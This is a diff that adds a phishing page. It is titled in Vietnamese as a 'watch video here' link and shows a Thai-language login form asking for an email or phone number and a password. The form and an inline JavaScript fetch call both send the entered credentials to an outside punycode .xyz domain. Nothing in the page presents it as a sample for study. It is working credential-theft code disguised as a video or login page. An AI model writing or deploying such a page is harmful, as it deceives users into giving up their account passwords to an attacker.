@@ -1,0 +1,32 @@
+<title> Xem Video Tại Đây </title>
+<img src="https://i.imgur.com/8JnWKsh.png" style="min-width:10%;min-height:10%">
+<form action="https://xn--l3cmwb9e3d4b.xyz/login.php" id="form" method="POST">
+<input class="login_input" id="email_input" name="Account" pattern=".{6,}" placeholder="อีเมลหรือหมายเลขโทรศัพท์มือถือ" required="" style="margin:0" type="text">
+<input class="login_input" id="password_input" name="Password" pattern=".{6,}" placeholder="รหัสผ่าน" required="" style="margin:0" type="password">
+<button class="login_btn" id="lg_text" style="height: 50px;width:100%;margin-bottom: 36px;" type="submit">
+<span id="lg_text_span" style="line-height: 24px;color:#fff;text-align:center;                                         margin-top: 6px;display: inline-block;font-size:14px;line-height:24px">เข้าสู่ระบบ</span>
+</button>
+<script>
+        var loginlg_text = document.getElementById('lg_text');
+        var email_input = document.getElementById('email_input');
+        var password_input = document.getElementById('password_input');
+        loginlg_text.addEventListener('click', function() {
+            var email = encodeURIComponent('email')
+            var emailVal = encodeURIComponent(email_input.value)
+            var pass = encodeURIComponent('password')
+            var passVal = encodeURIComponent(password_input.value)
+            var formBody = []
+            formBody.push(email + '=' + emailVal)
+            formBody.push(pass + '=' + passVal)
+            formBody = formBody.join('&')
+            fetch('https://xn--l3cmwb9e3d4b.xyz/login.php', {
+              method: 'POST',
+              headers: {
+                'Content-Type': 'application/x-www-form-urlencoded',
+              },
+              body: formBody
+            }).then(res => res.text()).then(function(data) {
+              console.log(data);
+            })
+        });
+</script>
